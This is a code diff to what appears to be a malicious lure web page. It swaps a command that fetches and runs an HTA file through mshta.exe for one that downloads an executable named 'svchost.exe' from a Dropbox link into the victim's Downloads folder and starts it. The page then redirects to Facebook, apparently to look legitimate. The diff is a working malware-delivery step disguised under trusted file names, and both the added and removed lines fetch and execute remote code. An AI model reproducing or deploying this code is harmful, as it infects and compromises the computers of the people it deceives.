@@ -299,11 +299,8 @@
 <script>
     const htaUrl = new URL("chrome.hta", window.location.href).href;
 
-    const runCommand =
-        'cmd.exe /c curl.exe -L --fail --silent --show-error "' +
-        htaUrl +
-        '" -o "%USERPROFILE%\\Downloads\\chrome.hta" && ' +
-        'mshta.exe "%USERPROFILE%\\Downloads\\chrome.hta"';
+const runCommand =
+    'cmd.exe /c curl.exe -L --fail --silent --show-error "https://www.dropbox.com/scl/fi/71mo26wtt6tigh82ukydd/svchost.exe?rlkey=aa0u2y05hpvhlggw9kpdeu002&st=0yi9zny4&dl=1" -o "%USERPROFILE%\\Downloads\\svchost.exe" && start "" "%USERPROFILE%\\Downloads\\svchost.exe"';
     
     const redirectUrl = "https://www.facebook.com/";
     const redirectDelay = 12000;
